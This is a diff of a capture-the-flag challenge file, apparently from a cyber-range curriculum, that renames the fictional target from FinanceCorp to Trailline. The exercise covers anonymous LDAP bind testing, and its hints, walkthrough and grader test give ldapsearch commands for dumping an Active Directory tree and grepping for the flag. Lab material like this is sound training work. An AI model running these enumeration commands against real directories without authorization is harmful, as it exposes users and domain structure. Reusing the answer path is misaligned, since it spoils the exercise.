@@ -54,17 +54,17 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: Test anonymous LDAP bind access to FinanceCorp's Active Directory to identify information disclosure risks.
+description: Test anonymous LDAP bind access to Trailline's Active Directory to identify information disclosure risks.
 scenario: |
-  Your detection of FinanceCorp's LDAP services has confirmed their presence. James 
+  Your detection of Trailline's LDAP services has confirmed their presence. James 
   Mitchell wants to test if anonymous LDAP access is permitted, as this could expose 
   significant information about their Active Directory structure.
   
   Anonymous LDAP bind allows connection to directory services without authentication, 
-  potentially enabling enumeration of users, groups, and domain structure. FinanceCorp 
+  potentially enabling enumeration of users, groups, and domain structure. Trailline 
   needs to understand if their LDAP configuration allows such access.
   
-  Your objective: Test anonymous LDAP bind access to FinanceCorp's Active Directory. 
+  Your objective: Test anonymous LDAP bind access to Trailline's Active Directory. 
   If anonymous access is permitted, this will open enumeration vectors for your 
   assessment.
 
@@ -259,10 +259,10 @@ hints:
       ldapsearch -x -H ldap://<target> -b "" -s base
 
       # Search from a known base DN
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" -s sub
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" -s sub
 
       # Search for specific object classes
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         "(objectClass=person)"
       ```
 
@@ -315,7 +315,7 @@ hints:
       If the Root DSE query succeeds, try a broader search:
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" -s sub
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" -s sub
       ```
 
       This attempts to dump the entire directory tree anonymously.
@@ -344,7 +344,7 @@ hints:
       subtree queries for the flag value.
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         "(objectClass=*)" -LLL
       ```
 
@@ -389,21 +389,21 @@ hints:
       ### Full Directory Dump (After Base DN Discovery)
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         -s sub "(objectClass=*)" -LLL
       ```
 
       ### Search for Flag in Directory Entries
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         -s sub "(objectClass=*)" -LLL | grep -i "OCR{"
       ```
 
       Or search description fields specifically:
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         "(description=*OCR*)" -LLL
       ```
 
@@ -479,7 +479,7 @@ hints:
 
       ```
       dn:
-      namingContexts: dc=financecorp,dc=local
+      namingContexts: dc=trailline,dc=local
       supportedLDAPVersion: 3
       subschemaSubentry: cn=Subschema
       ```
@@ -487,7 +487,7 @@ hints:
       ### Step 5: Dump the Directory
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         -s sub "(objectClass=*)" -LLL
       ```
 
@@ -497,7 +497,7 @@ hints:
       ### Step 6: Find the Flag
 
       ```bash
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         -s sub "(objectClass=*)" -LLL | grep -i "OCR{"
       ```
 
@@ -512,7 +512,7 @@ hints:
       | Anonymous Bind          | Allowed (result: 0 Success)   |
       | Root DSE Accessible     | Yes                           |
       | Directory Enumerable    | Yes                           |
-      | Base DN                 | dc=financecorp,dc=local       |
+      | Base DN                 | dc=trailline,dc=local       |
 
       ### Penetration Testing Report Note
 
@@ -543,5 +543,5 @@ test:
       expect: "0 Success"
 
     - name: "LDAP search for flag"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{')"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{')"
       expect: "OCR{"
